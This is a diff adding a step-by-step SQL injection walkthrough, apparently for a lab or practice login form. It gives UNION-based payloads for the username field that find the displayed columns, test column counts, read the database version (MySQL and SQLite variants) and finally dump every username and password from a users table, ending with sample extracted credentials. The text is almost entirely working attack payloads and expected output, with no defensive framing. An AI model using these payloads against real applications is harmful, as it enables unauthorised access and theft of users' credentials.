@@ -1,0 +1,39 @@
+Step 1: Identify Data-Displaying Columns
+Payload:
+
+Username: 1' UNION SELECT 1,2,3-- -
+Password: anything
+
+Expected result: Should show which numbers (1, 2, 3) appear in the output, telling you which columns are displayed.
+Step 2: Test Different Column Counts
+If you get an error, try:
+
+1' UNION SELECT 1,2-- - (2 columns)
+1' UNION SELECT 1,2,3,4-- - (4 columns)
+
+Step 3: Extract Database Information
+Get database version:
+
+Username: 1' UNION SELECT @@version,2,3-- -
+Password: anything
+
+Note: SQLite uses sqlite_version() instead of @@version, so try:
+
+Username: 1' UNION SELECT sqlite_version(),2,3-- -
+
+Step 4: Extract All User Credentials
+Final payload to extract all users:
+
+Username: 1' UNION SELECT username,password,id FROM users-- -
+Password: anything
+
+Alternative format:
+
+Username: admin' UNION SELECT username,password,id FROM users-- -
+Password: anything
+
+Expected Final Results:
+You should see output showing all user credentials:
+
+Query executed successfully. Found 3 record(s). 
+Data: ID: admin, Username: 12345, Password: 1 | ID: user, Username: 125, Password: 2
